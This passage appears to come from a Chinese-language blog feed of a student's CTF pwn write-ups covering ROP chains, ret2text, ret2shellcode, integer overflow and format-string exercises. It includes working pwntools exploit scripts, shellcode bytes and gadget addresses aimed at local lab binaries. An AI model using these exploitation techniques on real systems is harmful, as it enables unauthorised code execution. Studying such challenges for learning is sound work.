+（_QWORD )(a1 + 8 * v4)：一个指向 8 字节内存空间的地址（v2的地址+8v4的值）
+而v3就是这个地址内存放的值
+而我们要把v3的值写到返回地址这个位置去
+接着算偏移：0x40+8&#x3D;72，72&#x2F;8&#x3D;9
+故v4&#x3D;9
+接着再构造rop链
+构造规则
+[pop rax ; ret 地址]  -&gt;  [59][pop rdi ; ret 地址]  -&gt;  [/bin/sh 地址][pop rsi ; ret 地址]  -&gt;  [0][pop rdx ; ret 地址]  -&gt;  [0][syscall 地址]
+
+再寻找各个地址
+xiaowu@localhost:~/Downloads$ ROPgadget --binary calc --only &quot;pop|ret&quot;Gadgets information============================================================0x0000000000401447 : pop rax ; ret0x000000000040115d : pop rbp ; ret0x000000000040144c : pop rdi ; ret0x0000000000401456 : pop rdx ; ret0x0000000000401451 : pop rsi ; ret0x0000000000401016 : ret0x00000000004011a1 : ret 0x40be0x00000000004013c3 : ret 0x458b0x00000000004017c3 : ret 0x89480x0000000000401239 : ret 0x8b48Unique gadgets found: 10
+
+再找syscall的地址
+xiaowu@localhost:~/Downloads$ ROPgadget --binary calc | grep syscall0x0000000000401458 : nop ; ud2 ; syscall0x0000000000401455 : or ebx, dword ptr [rdx - 0x3d] ; nop ; ud2 ; syscall0x000000000040145b : syscall0x0000000000401459 : ud2 ; syscall
+
+由图知为0x40145b
+还要bin&#x2F;sh的地址
+xiaowu@localhost:~/Downloads$ ROPgadget --binary calc --string=&quot;/bin/sh&quot;Strings information============================================================0x0000000000402010 : /bin/sh
+
+最后就可以构造我们的rop链了
+最后再让ai帮我们写一下for循环（不会写……）
+from pwn import *p=remote(&#x27;127.0.0.1&#x27;,34071)pop_rax = 0x401447pop_rdi = 0x40144cpop_rsi = 0x401451pop_rdx = 0x401456syscall = 0x40145bbinsh   = 0x402010rop_chain = [    pop_rax, 0x3b,    pop_rdi, binsh,    pop_rsi, 0,    pop_rdx, 0,    syscall]for i, val in enumerate(rop_chain):    p.sendline(b&#x27;1&#x27;)    p.sendline(str(9 + i).encode())    p.sendline(hex(val)[2:].encode())p.sendlineafter(b&#x27;&gt; &#x27;, b&#x27;7&#x27;)p.interactive()
+
+关于最后的for循环的解析：
+
+enumerate(rop_chain) 会把这个列表变成“带编号”的形式。每次循环，它给你两个东西：
+i：编号，从 0 开始，第一次是 0，第二次是 1，第三次是 2……
+val：当前位置上的值，比如第一次是 pop_rax 的地址，第二次是 0x3b……
+
+
+
+所以这个 for 循环的意思就是：挨个取出 ROP 链里的每一个值，同时知道它是第几个。
+
+p.sendline(hex(val)[2:].encode())
+
+
+hex(val)：把数字转成带 0x 的十六进制字符串（如 &#39;0x401447&#39;）。
+
+[2:]：切片，去掉 0x 前缀，变成 &#39;401447&#39;。
+
+.encode()：转成字节串 b&#39;401447&#39;，然后发送。
+
+为什么不能带 0x？因为程序里的 read_hex 只认纯十六进制字符，看到 x 会直接报错退出。
+
+str(9 + i).encode()
+
+9 + i 是整数（比如 9）。
+
+str(9) 把它变成字符串 &#39;9&#39;。
+
+&#39;9&#39;.encode() 把它变成字节串 b&#39;9&#39;。
+
+发给程序，程序用 read_decimal 读到数字 9。
+
+
+所学知识：
+
+ROP 链的构造
+ROPgadget 的使用
+C 代码的部分分析
+
+pwn–rop+ret2text先检查保护机制
+xiaowu@localhost:~/Downloads$ pwn checksec call[*] &#x27;/home/xiaowu/Downloads/call&#x27;    Arch:     amd64-64-little    RELRO:    Partial RELRO    Stack:    No canary found    NX:       NX enabled    PIE:      No PIE (0x400000)
+
+再拖进IDA
+ssize_t take_message()&#123;  __int64 v1; // [rsp+0h] [rbp-58h] BYREF  puts(s: &quot;(When feel alone)&quot;);  puts(s: &quot;(Just call my name)&quot;);  puts(s: &quot;I will hear your voice -- leave your message after the tone.&quot;);  return read(fd: 0, buf: &amp;v1, nbytes: 0x70u);&#125;
+
+由最后一行可知发生了溢出
+再算偏移量
+pwndbg&gt; cyclic -l 0x6161617861616177Finding cyclic pattern of 4 bytes: b&#x27;waaa&#x27; (hex: 0x77616161)Found at offset 88
+
+偏移量为88（疑惑：恰好为0x58，没有加rbp本身的8字节）
+读取112字节，有24字节溢出，而且经过ROPgadget搜索找不到binsh字符串和system函数
+故我们要写入binsh字符串找到可写的.bss部分
+.bss:00000000004040A0                 public nameplate.bss:00000000004040A0 nameplate       db    ? ;
+
+有个（name盘子）盲猜要用这个
+经锤子后得知用2段读即构建2段payload
+我们的目的：把 /bin/sh 写进 .bss 段，再调用 system 执行它。
+字节数一直超出限制，已卡在构造rop链好几个小时了
+
+]]></content>
+      <categories>
+        <category>漏洞笔记</category>
+      </categories>
+      <tags>
+        <tag>Pwn</tag>
+        <tag>格式化字符串</tag>
+        <tag>ROP</tag>
+        <tag>ret2text</tag>
+        <tag>OOB</tag>
+        <tag>pwntools</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>pwn--rop+ret2text</title>
+    <url>/2026/11/20/pwn-rop-ret2text/</url>
+    <content><![CDATA[依旧是上周卡我7，8个小时的题目
+首先我们要调用read函数将/bin/sh写入.bss段，而且还只能写24字节
+错误示例：
+from pwn import *p=remote(&#x27;127.0.0.1&#x27;,34085)context(arch=&#x27;amd64&#x27;, os=&#x27;linux&#x27;, log_level=&#x27;debug&#x27;)nameplate_addr=0x4040A0takemassage_addr=0x401260pop_rdi_addr=0x401250system_plt=0x401080read_plt = 0x401090payload1=b&#x27;A&#x27;*88+p64(pop_rdi_addr)+p64(nameplate_addr)+p64(read_plt)payload2=b&#x27;A&#x27;*80+p64(pop_rdi_addr)+p64(nameplate_addr)+p64(system_plt)p.send(payload1)p.send(b&#x27;/bin/sh\x00&#x27;)p.send(payload2)p.interactive
+
+将/bin/sh写入.bss后不知道该如何控制返回地址
+导致无法回到take_massage再次读取
+出题人提示：试着动调一下，看看第一次read后寄存器的残留，想办法把rsi指向.bss，触发第二次read
+思考ing
+pwn–shellcode检查保护机制
+xiaowu@localhost:~/Downloads/shellcodegate$ pwn checksec pwn[*] &#x27;/home/xiaowu/Downloads/shellcodegate/pwn&#x27;    Arch:       amd64-64-little    RELRO:      Full RELRO    Stack:      No canary found    NX:         NX enabled    PIE:        PIE enabled
+
+与寻常的不一样，这题开了NX
+拖进IDA
+buf = mmap(addr: nullptr, len: 0x1000u, prot: 7, flags: 34, fd: -1, offset: 0);if ( buf == (void *)-1LL )&#123;  perror(s: &quot;mmap&quot;);  exit(status: 1);&#125;if ( read(fd: 0, buf, nbytes: 0xFu) &lt;= 0 )&#123;  puts(s: &quot;No shellcode?&quot;);  exit(status: 1);&#125;clean_and_jump(buf);_libc_csu_init();return result;
+
+public clean_and_jumpclean_and_jump proc nearbuf= qword ptr -48hshellcode_addr= qword ptr -40hvar_38= qword ptr -38h; __unwind &#123;endbr64push    rbpmov     rbp, rsppush    r15push    r14push    r13push    r12push    rbxmov     [rbp+buf], rdimov     rax, fs:28hmov     [rbp+var_38], raxxor     eax, eaxmov     rax, [rbp+buf]mov     [rbp+shellcode_addr], raxmov     r15, [rbp+shellcode_addr]lea     rax, [r15+8]push    raxxor     rax, raxxor     rbx, rbxxor     rcx, rcxxor     rdx, rdxxor     rsi, rsixor     rdi, rdixor     r8, r8xor     r9, r9xor     r10, r10xor     r11, r11xor     r12, r12xor     r13, r13xor     r14, r14retn; &#125; // starts at 11E9clean and jump endp ; sp-analysis failed
+
+看clean and jump的汇编
+由图可以看到清零了众多寄存器，但r15保持不变
+而且程序从buf的第9个字节开始执行
+lea     rax, [r15+8]push    rax
+
+rsp=buf+8
+用gdb调试后发现
+r15    0x7ffff7fba000RSP    0x7fffffffdbb0 → 0x7ffff7fba008
+
+故r15=buf
+先构造一段rop链，并用asm生成一段机器码
+push r15; pop rdi：利用程序保留下来的缓冲区地址，让 RDI 指向 &#x2F;bin&#x2F;sh
+al（rax的最低8位，一个字节）：利用 rax 已经为零的条件，把 RAX 设置为 59
+push r15pop rdimov al, 0x3bsyscall
+
+41 57        push    r155f           pop     rdib0 3b        mov     al, 0x3b0f 05        syscall
+
+攻击脚本
+from pwn import *context.clear(arch=&quot;amd64&quot;, os=&quot;linux&quot;)io=remote(&#x27;127.0.0.1&#x27;,44563)shellcode = bytes.fromhex(&quot;41575fb03b0f05&quot;)payload = b&quot;/bin/sh\x00&quot;+ shellcodeio.recvuntil(b&quot;Submit your shellcode:&quot;)io.send(payload)io.interactive()
+
+
+]]></content>
+      <categories>
+        <category>漏洞笔记</category>
+      </categories>
+      <tags>
+        <tag>Pwn</tag>
+        <tag>ROP</tag>
+        <tag>ret2text</tag>
+        <tag>shellcode</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>pwn1--整数溢出</title>
+    <url>/2026/11/20/pwn-int-overflow/</url>
+    <content><![CDATA[将附件拖入IDA并找到main函数分析伪c代码
+int __fastcall main(int argc, const char **argv, const char **envp)&#123;  int gain; // [rsp+8h] [rbp-8h] BYREF  int level; // [rsp+Ch] [rbp-4h]  level = 2147483640;  puts(s: &amp;s);  sleep(seconds: 1u);  puts(s: &quot;&gt; /xp set joker233 2147483640 levels&quot;);  sleep(seconds: 1u);  puts(s: &amp;byte_402050);  sleep(seconds: 1u);  puts(s: &amp;byte_40207E);  sleep(seconds: 1u);  fwrite(ptr: &amp;unk_402097, size: 1u, n: 2u, s: stdout);  fflush(stream: stdout);  setvbuf(stream: stdin, buf: nullptr, modes: 2, n: 0);  if ( (unsigned int)__isoc99_scanf(a1: &amp;unk_40209A, a2: &amp;gain) == 1 )  &#123;    if ( gain &gt; 0 &amp;&amp; gain &lt;= 100 )    &#123;      level += gain;      if ( level &gt;= 0 )      &#123;        puts(s: &amp;byte_40210D);      &#125;      else      &#123;        puts(s: &amp;byte_4020C8);        sleep(seconds: 1u);        puts(s: &amp;byte_4020F7);        give_shell();      &#125;      return 0;    &#125;    else    &#123;      puts(s: &amp;byte_4020AA);      return 0;    &#125;  &#125;  else  &#123;    puts(s: &amp;byte_40209D);    return 1;  &#125;&#125;
+
+int level; // [rsp+Ch] [rbp-4h]level = 2147483640;
+
+由图可以看到：level&#x3D;2147483640且为int型变量
+int型变量最大值为2147483647
+而level+&#x3D;gain level += gain;
+要达到整数溢出效果gain要不小于8且gain&lt;&#x3D;100
+if ( level &gt;= 0 )&#123;  puts(s: &amp;byte_40210D);&#125;else&#123;  puts(s: &amp;byte_4020C8);  sleep(seconds: 1u);  puts(s: &amp;byte_4020F7);  give_shell();
+
+故输入8~100的数即可整数溢出使得level&lt;0
+拿到shell
+pwn2–c语言的常见函数与pwntools的基础使用拖进ida反编译
+int __fastcall main(int argc, const char **argv, const char&#123;  int buf; // [rsp+Ch] [rbp-54h] BYREF  char dest[72]; // [rsp+10h] [rbp-50h] BYREF  unsigned __int64 v6; // [rsp+58h] [rbp-8h]  v6 = __readfsqword(0x28u);  buf = 0;  inital(a1: argc, a2: argv, a3: envp);  puts(s: &quot;Level 1. send() vs. sendline()&quot;);  printf(format: &quot;Input: &quot;);  strcpy(dest, src: bad);  read(fd: 0, buf: dest, nbytes: 8u);  if ( strncmp(s1: dest, s2: good, n: 8u) != 0 )    die();  printf(format: &quot;Input: &quot;);  strcpy(dest, src: bad);  fgets(s: dest, n: 64, stream: stdin);  if ( strncmp(s1: dest, s2: good, n: 8u) != 0 )    die();  puts(s: &quot;Level 2. p32() vs. str()&quot;);  printf(format: &quot;Input: &quot;);  buf = 0;  __isoc99_scanf(a1: &quot;%d&quot;, &amp;buf);  if ( buf != 1131796 )    die();  printf(format: &quot;Do you want a getc(stdin)[y/N]? &quot;);  read(fd: 0, buf: dest, nbytes: 1u);  if ( dest[0] == 121 || dest[0] == 89 )    getc(stream: stdin);  printf(format: &quot;Input: &quot;);  buf = 0;  read(fd: 0, &amp;buf, nbytes: 4u);  if ( buf != 26318864 )    die();  puts(s: &quot;Level 3. \\0 or not&quot;);  printf(format: &quot;Input: &quot;);  strcpy(dest, src: bad);  fgets(s: dest, n: 9, stream: stdin);  if ( strncmp(s1: dest, s2: good) != 0 )    die();  printf(format: &quot;Input: &quot;);  strcpy(dest, src: bad);  fread(ptr: dest, size: 1u, n: 0xAu, stream: stdin);  if ( strncmp(s1: dest, s2: good) != 0 )    die();  printf(format: &quot;Input: &quot;);  strcpy(dest, src: bad);  __isoc99_scanf(a1: &quot;%8s&quot;, dest);  if ( strncmp(s1: dest, s2: good) != 0 )    die();  puts(s: &quot;Congratulations! Give you a shell~&quot;);  system(command: &quot;/bin/sh&quot;);  return 0;
+
+level1read(fd: 0, buf: dest, nbytes: 8u);
+
+由图知读取长度为8个字节
+if ( strncmp(s1: dest, s2: good, n: 8u) != 0 )  die();
+
+由图知要使dest的前8个字节与good相等
+查看good（指针）储存的内容
+.data:0000000000004010  good            dq 2008h                     ; DATA XREF: main+7B↑r
+
+
+dq：Define Quadword。在64位程序中，dq 代表定义 8 个字节 的数据。
+
+.rodata:0000000000002008            db 49h ; I.rodata:0000000000002009            db 4Ch ; L.rodata:000000000000200A            db 6Fh ; o.rodata:000000000000200B            db 76h ; v.rodata:000000000000200C            db 65h ; e.rodata:000000000000200D            db 50h ; P.rodata:000000000000200E            db 77h ; w.rodata:000000000000200F            db 6Eh ; n
+
+send与sendline的区别：send(data)：发送纯数据data，末尾不添加任何字符。
+sendline(data)：发送数据data，末尾自动追加一个换行符\n
+若用sendline发送ILovePwn则会导致缓冲区残留一个\n使得fgets读到换行符后直接停止，
+进而导致第二个strncmp不等于0直接die
+第二次发送时调用了fgets必须读到换行符否则就会一直等待故第二次发送可以直接用sendline也可以用send但要在末尾加个\n
+level2__isoc99_scanf(a1: &quot;%d&quot;, &amp;buf);if ( buf != 1131796 )  die();
+
+由图知要输入1131796且调用了scanf（要读到换行符才结束）
+故可直接用sendline或用send在末尾加一个\n
+printf(format: &quot;Do you want a getc(stdin)[y/N]? &quot;);read(fd: 0, buf: dest, nbytes: 1u);if ( dest[0] == 121 || dest[0] == 89 )  getc(stream: stdin);
+
+由于scanf与read是2个不同的缓冲区两个不同的缓冲区
+
+用户空间缓冲区（stdio缓冲区）：
+由C标准库（libc）维护。
+scanf、gets、fgets、printf等标准I&#x2F;O函数使用的是这个缓冲区。
+它的目的是为了减少系统调用，提高效率（一次性从内核读一大块，比如4096字节）。
+
+
+内核空间缓冲区（系统调用缓冲区&#x2F;socket缓冲区）：
+由操作系统维护。
+read、write、recv、send等系统调用直接与这个缓冲区交互。
+
+
+
+故可以不用考虑sendline残留的\n，直接用send
+同时getc（stdin）又把\n给取走了，故后续状态这个缓冲区又变空了
+read(fd: 0, &amp;buf, nbytes: 4u);if ( buf != 26318864 )
+
+再看这个图可知read读4个字节，直接发不行，要用p32满足其4个字节的要求
+level3printf(format: &quot;Input: &quot;);strcpy(dest, src: bad);fgets(s: dest, n: 9, stream: stdin);if ( strcmp(s1: dest, s2: good) != 0 )  die();
+
+调用fgets函数（读到\n会停止，同时末尾自动补\0）
+由图知最多读8个字节（fgets末尾会自动补\0）
+故不能用sendline（结尾会补\n使得缓冲区多出来一个\n影响后面运行）
+printf(format: &quot;Input: &quot;);strcpy(dest, src: bad);fread(ptr: dest, size: 1u, n: 0xAu, stream: stdin);if ( strcmp(s1: dest, s2: good) != 0 )  die();
+
+每个元素的大小为1个字节，一共读10个元素故fread读10个字节
+再用\x00补齐字节数 好处：
+
+不像 \n（0x0a）：\n 会触发 fgets 截断，会在缓冲区里残留并污染后续的 scanf 或 read。\x00 不会触发任何格式化解析。
+不像可见字符（如 a、1）：可见字符会被后续的 strncmp、strlen 视作有效数据，可能导致越界比较或长度计算错误。\x00 是极其安静的“隐形人”。
+不触发空白符跳过：它也不会像空格那样被 scanf 跳过（scanf 跳过的是空白符，\x00 不是空白符）。
+
+printf(format: &quot;Input: &quot;);strcpy(dest, src: bad);__isoc99_scanf(a1: &quot;%8s&quot;, dest);if ( strcmp(s1: dest, s2: good) != 0 )  die();
+
+最后再用sendline输入ILovePwn即可
+攻击脚本为：
+from pwn import *io = remote(&#x27;127.0.0.1&#x27;, 44867)io.send(b&#x27;ILovePwn&#x27;)io.send(b&#x27;ILovePwn\n&#x27;)io.send(b&#x27;1131796\n&#x27;)io.send(b&#x27;y&#x27;)io.send(p32(26318864))io.send(b&#x27;ILovePwn&#x27;)io.send(b&#x27;ILovePwn\x00a&#x27;)io.sendline(b&#x27;ILovePwn&#x27;)io.interactive()
+
+注：为什么用recvuntil(b&#39;Input: &#39;)会报错？–printf(&quot;Input: &quot;) 没有换行
+总结（学到的知识点）：
+
+strncmp：遇到 \0 会停止
+fgets：遇到 \n、读满 n-1 个字符时停止，结尾自动补 \0
+如果发了 sendline，\n 会被吞进 dest；如果长度刚好卡在 n-1，\n 会残留在缓冲区，污染下一个函数
+fread：读满 size * nmemb 个字节停止（用 \x00 补齐字节数）
+scanf：会把 \n 残留在缓冲区
+strcpy：把 src 字符串复制到 dest，遇到 \0 停止复制（且会把 \0 一起复制过去）
+read：按固定字节数读取，完全不认 \n，会把 \n 当作普通数据读入，缓冲区与以上函数不同
+
+send与sendline的区别
+
+recvuntil的局限
+
+用 \x00 补齐字节
+
+缓冲区
+
+
+pwn3–ret2shellcodexiaowu@localhost:~/Downloads/abyssshellcode$ file pwnpwn: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=5eac8505d3c95b31742cb940ce638c691a6f98ea, for GNU/Linux 3.2.0, with debug_info, not stripped
+
+用file查看文件类型可知为64位架构
+依旧拖进IDA
+int __fastcall main(int argc, const char **argv, const char **envp)&#123;  void *buf; // [rsp+8h] [rbp-18h]  setbuf(stream: stdin, buf: nullptr);  setbuf(stream: stdout, buf: nullptr);  setbuf(stream: stderr, buf: nullptr);  puts(s: &quot;Give me your shellcode:&quot;);  buf = mmap(addr: nullptr, len: 0x1000u, prot: 7, flags: 34, fd: -1, offset: 0);  if ( buf == (void *)-1LL )  &#123;    perror(s: &quot;mmap&quot;);    exit(status: 1);  &#125;  if ( read(fd: 0, buf, nbytes: 0x1000u) &lt;= 0 )  &#123;    puts(s: &quot;No shellcode?&quot;);    exit(status: 1);  &#125;  ((void (*)(void))buf)();  return 0;&#125;
+
+分析代码
+buf = mmap(addr: nullptr, len: 0x1000u, prot: 7, flags: 34, fd: -1, offset: 0);
+
+第三个参数7。
+7 &#x3D; 1 | 2 | 4，代表：
+
+1：可读
+2：可写
+4：可执行
+
+所以这块内存既能写，又能执行。
+buf 就是这块内存的地址
+((void (*)(void))buf)();
+
+(void (*)(void))buf 是一个强制类型转换：
+
+把 buf 这个“无类型指针”转换成“函数指针”。
+转换后，buf 的值（也就是那个内存地址）被当作一个函数的入口地址。
+
+而这个函数就是写入的那段 shellcode
+攻击脚本
+from pwn import *context(arch=&#x27;amd64&#x27;, os=&#x27;linux&#x27;)io = remote(&#x27;127.0.0.1&#x27;, 35127)shellcode = asm(shellcraft.sh())io.sendline(shellcode)io.interactive()
+
+
+shellcraft.sh() 生成汇编代码字符串；
+asm() 把这段汇编代码翻译成机器码字节；
+最终 shellcode 就是一个 64 位 Linux 下执行 /bin/sh 的机器码：execve(&quot;/bin/sh&quot;, NULL, NULL)
+arch=&#39;amd64&#39;含义：指定目标 CPU 架构为 x86-64，也就是 64 位 架构。
+
+反思：
+xiaowu@localhost:~/Downloads/abyssshellcode$ pwn checksec pwn[*] &#x27;/home/xiaowu/Downloads/abyssshellcode/pwn&#x27;    Arch:     amd64-64-little    RELRO:    Full RELRO    Stack:    No canary found    NX:       NX enabled    PIE:      PIE enabled
+
+PIE与NX均开启为什么没什么作用？
+原因：1.这道题不需要知道任何代码地址；不需要 gadget；buf 是 mmap 返回的映射区地址，程序自己保存并调用；发送的
+shellcod直接在那块内存里执行。所以，PIE 开启不影响利用。
+2.mmap 取出来的这块内存可读、可写、可执行，不受 NX 对栈的限制。
+拓展：
+prot 由三个位组成：
+
+
+
+值
+二进制
+含义
+
+
+
+1
+001
+PROT_READ（可读）
+
+
+2
+010
+PROT_WRITE（可写）
+
+
+4
+100
+PROT_EXEC（可执行）
+
+
+它们可以按位或组合：
+
+
+
+十进制
+二进制
+权限
+
+
+
+0
+000
+不可访问
+
+
+1
+001
+只读
+
+
+2
+010
+只写
+
+
+3
+011
+可读 + 可写
+
+
+4
+100
+只可执行
+
+
+5
+101
+可读 + 可执行
+
+
+6
+110
+可写 + 可执行
+
+
+7
+111
+可读 + 可写 + 可执行
+
+
+pwn4–ret2text先用checksec检查保护机制
+xiaowu@localhost:~/Downloads/heavensdoor$ pwn checksec heavensdoor[*] &#x27;/home/xiaowu/Downloads/heavensdoor/heavensdoor&#x27;    Arch:     amd64-64-little    RELRO:    Partial RELRO    Stack:    No canary found    NX:       NX enabled    PIE:      No PIE (0x400000)
+
+再拖进IDA反编译
+int __fastcall main(int argc, const char **argv, const char **envp)&#123;  __int64 v4; // [rsp+0h] [rbp-28h] BYREF  setvbuf(stream: stdout, buf: nullptr, modes: 2, n: 0);  setvbuf(stream: stdin, buf: nullptr, modes: 2, n: 0);  setvbuf(stream: stderr, buf: nullptr, modes: 2, n: 0);  puts(s: &quot;******************************************&quot;);  puts(s: &quot;*              Heavensdoor               *&quot;);  puts(s: &quot;******************************************&quot;);  puts(s: &quot;You found a door nobody ever opens.&quot;);  puts(s: &quot;Now, knock.&quot;);  read(fd: 0, buf: &amp;v4, nbytes: 0x100u);  puts(s: &quot;Nothing happens... right?&quot;);  return 0;&#125;
+
+同时看到函数列表有一个heavens_door函数，并根据左下角得到地址为0x401240
+int heavens_door()&#123;  puts(s: &quot;Knock, knock.&quot;);  puts(s: &quot;It&#x27;s open. Come in.&quot;);  system(command: &quot;/bin/sh&quot;);  return puts(s: &quot;The door closes behind you.&quot;);&#125;
+
+只要跳到这个函数我们就可以拿到shell了
+先算偏移量：由图可知v4距离rbp0x28，即40个字节
+又根据汇编中main函数的结尾
+add     rsp, 28hretn
+
+不是leave，retn故偏移量直接就是40，不用加8
+也可以直接用gdb的cyclic算偏移量
+pwndbg&gt; cyclic -l 0x6161616c6161616bFinding cyclic pattern of 4 bytes: b&#x27;kaaa&#x27; (hex: 0x6b616161)Found at offset 40
+
+再找到ret地址解决栈对齐问题
+xiaowu@localhost:~/Downloads/heavensdoor$ ROPgadget --binary ./heavensdoor | grep &quot;: ret&quot;0x000000000040101a : ret
+
+最后再用payload.ljust补齐100字节防止read卡死
+攻击脚本
+from pwn import *io = remote(&#x27;127.0.0.1&#x27;, 44263)offset = 40ret_addr = 0x40101aheavens_door_addr = 0x401240payload  = b&#x27;A&#x27; * offsetpayload += p64(ret_addr)payload += p64(heavens_door_addr)payload = payload.ljust(0x100, b&#x27;A&#x27;)io.sendline(payload)io.interactive()
+
+反思：为什么要栈对齐
+在 64 位 CPU 的指令集里，有一类特殊的指令叫 SSE 指令（比如 movaps）。
+这类指令在执行时，强制要求内存地址必须是 16 的倍数。
+如果 CPU 发现你要操作的地址不是 16 的倍数，它就会直接抛出异常（报 SIGSEGV），程序瞬间崩溃。
+而 system 函数是 libc 里的“大杂烩”，它内部为了实现高性能，大量使用了这类 SSE 指令。所以，在调用 system 时，栈指针 rsp 必须刚好是 16 字节对齐的。
+用溢出攻击时，发生了什么？通过栈溢出覆盖返回地址，然后用一条 ret 指令强行跳过去。跳过了正常的 call 指令此时栈上少了一个返回地址
+
+跳过去时：ret 指令弹出了填写的目标地址，rsp 增加了 8 字节。
+进入目标函数（比如 heavens_door）时：此时 rsp 的地址是 16n - 8（不对齐）。
+
+pwn5–格式化字符串=== 格式化打印机 ===8 个位置里放着一些数，你需要用格式串找到标记，再完成目标%lx 依次取数并打印十六进制；点号只是分隔符，l 是小写字母 L直接输入格式串可以探索；输入 submit 后，下一行才作为答案hint: 思路   map: 已发现的位置   explore: 取消提交   quit: 退出=== 1/3  找到标记 ===  找到 41414141，先试着打印，确定它是第几个数  最后只用一个取数规则打印它，不能直接写数字  这 8 个数放在哪里？（调用 printf 时的位置示意）  第 1~5 个在寄存器里，第 6~8 个在栈里，???????? 表示还没取过+--------+--------------+----------+----------+| 编号   | 位置         | 数值     | 首次步骤 |+--------+--------------+----------+----------+| 1      | RSI          | ???????? | -        || 2      | RDX          | ???????? | -        || 3      | RCX          | ???????? | -        || 4      | R8           | ???????? | -        || 5      | R9           | ???????? | -        |+--------+--------------+----------+----------+| 6      | [RSP+0x08]   | ???????? | -        || 7      | [RSP+0x10]   | ???????? | -        || 8      | [RSP+0x18]   | ???????? | -        |+--------+--------------+----------+----------+RSI 等是寄存器名称；[RSP+0x08] 表示从栈顶往后 8 字节的位置
+
+根据题目提示用%lx取数并打印
+探索&gt; %lx.%lx.%lx.%lx.%lx.%lx.%lx.%lx你写的规则： [%lx.%lx.%lx.%lx.%lx.%lx.%lx.%lx]打印结果：   [2a.22222222.33333333.44444444.55555555.42424242.41414141.88888888]这 8 个数放在哪里？（调用 printf 时的位置示意）第 1~5 个在寄存器里，第 6~8 个在栈里，???????? 表示还没取过+--------+--------------+----------+----------+| 编号   | 位置         | 数值     | 首次步骤 |+--------+--------------+----------+----------+| 1      | RSI          | 0000002a | 1        || 2      | RDX          | 22222222 | 2        || 3      | RCX          | 33333333 | 3        || 4      | R8           | 44444444 | 4        || 5      | R9           | 55555555 | 5        |+--------+--------------+----------+----------+| 6      | [RSP+0x08]   | 42424242 | 6        || 7      | [RSP+0x10]   | 41414141 | 7        || 8      | [RSP+0x18]   | 88888888 | 8        |+--------+--------------+----------+----------+RSI 等是寄存器名称；[RSP+0x08] 表示从栈顶往后 8 字节的位置它是这样取数的（从第 1 个开始）：第 1 步  %lx    -&gt; 第 1 个数  -&gt; RSI          -&gt; 打印 2a第 2 步  %lx    -&gt; 第 2 个数  -&gt; RDX          -&gt; 打印 22222222第 3 步  %lx    -&gt; 第 3 个数  -&gt; RCX          -&gt; 打印 33333333第 4 步  %lx    -&gt; 第 4 个数  -&gt; R8           -&gt; 打印 44444444第 5 步  %lx    -&gt; 第 5 个数  -&gt; R9           -&gt; 打印 55555555第 6 步  %lx    -&gt; 第 6 个数  -&gt; [RSP+0x08]   -&gt; 打印 42424242第 7 步  %lx    -&gt; 第 7 个数  -&gt; [RSP+0x10]   -&gt; 打印 41414141第 8 步  %lx    -&gt; 第 8 个数  -&gt; [RSP+0x18]   -&gt; 打印 88888888这里只是把数取出来打印，原来的数没有被改动「探索」准备好后输入 submit探索&gt;
+
+由图可知我们要取第七个数，故为%7$lx
+再看第二关
+=== 2/3  编号还是宽度 ===  目标：000041414141.000042424242  找到两个标记，按这个顺序打印，每个补零到 12 位  最终格式串最多 17 个字符；探索时不受这个限制
+
+均补0到12位，故为 %7$012lx.%6$012lx
+再看第三关
+=== 3/3  重新定位，再组合 ===  位置已重新打乱，之前的编号不能直接照搬  目标：42424242.41414141.41414141.0000002a.%  先找位置，再按顺序取数；同一个标记要取两次，最多 40 个字符  这 8 个数放在哪里？（调用 printf 时的位置示意）  第 1~5 个在寄存器里，第 6~8 个在栈里，???????? 表示还没取过+--------+--------------+----------+----------+| 编号   | 位置         | 数值     | 首次步骤 |+--------+--------------+----------+----------+| 1      | RSI          | ???????? | -        || 2      | RDX          | ???????? | -        || 3      | RCX          | ???????? | -        || 4      | R8           | ???????? | -        || 5      | R9           | ???????? | -        |+--------+--------------+----------+----------+| 6      | [RSP+0x08]   | ???????? | -        || 7      | [RSP+0x10]   | ???????? | -        || 8      | [RSP+0x18]   | ???????? | -        |+--------+--------------+----------+----------+RSI 等是寄存器名称；[RSP+0x08] 表示从栈顶往后 8 字节的位置
+
+再取一次
+探索&gt; %lx.%lx.%lx.%lx.%lx.%lx.%lx.%lx你写的规则： [%lx.%lx.%lx.%lx.%lx.%lx.%lx.%lx]打印结果：   [42424242.22222222.41414141.55555555.44444444.2a.33333333.88888888]这 8 个数放在哪里？（调用 printf 时的位置示意）第 1~5 个在寄存器里，第 6~8 个在栈里，???????? 表示还没取过+--------+--------------+----------+----------+| 编号   | 位置         | 数值     | 首次步骤 |+--------+--------------+----------+----------+| 1      | RSI          | 42424242 | 1        || 2      | RDX          | 22222222 | 2        || 3      | RCX          | 41414141 | 3        || 4      | R8           | 55555555 | 4        || 5      | R9           | 44444444 | 5        |+--------+--------------+----------+----------+| 6      | [RSP+0x08]   | 0000002a | 6        || 7      | [RSP+0x10]   | 33333333 | 7        || 8      | [RSP+0x18]   | 88888888 | 8        |+--------+--------------+----------+----------+
+
+根据表格输入指令
+探索&gt; submit下一行提交答案，最多 40 个字符提交&gt; %1$lx.%3$lx.%3$lx.%6$08lx.%%  你写的规则： [%1$lx.%3$lx.%3$lx.%6$08lx.%%]  打印结果：   [42424242.41414141.41414141.0000002a.%]输入 cat /flag 查看 flag
+
+注意
+真正存放的值是0x2a故要补0到8字节
+核心：%[参数编号$][标志][宽度][长度]类型
+拓展
+
+
+
+写法
+含义
+
+
+
+%N$lx
+十六进制，不补零
+
+
+%N$08lx
+十六进制，补零到 8 位
+
+
+%N$012lx
+十六进制，补零到 12 位
+
+
+%N$p
+指针格式（带 0x）
+
+
+%N$d
+十进制
+
+
+%N$s
+字符串（把参数当指针）
+
+
+%N$n
+写入（把已打印字符数写入该地址
+
+
+
+]]></content>
+      <categories>
+        <category>漏洞笔记</category>
+      </categories>
+      <tags>
+        <tag>Pwn</tag>
+        <tag>格式化字符串</tag>
+        <tag>ret2text</tag>
+        <tag>pwntools</tag>
+        <tag>整数溢出</tag>
+        <tag>ret2shellcode</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>pwn--tiny--XOR解码</title>
+    <url>/2026/11/20/pwn-tiny-xor/</url>
+    <content><![CDATA[远程环境保证无额外参数启动./tiny，即argc==1
+如果没有头绪，不妨跟着gdb完整走一遍程序
+根据提示要跟着gdb跑一遍
+先检查保护机制
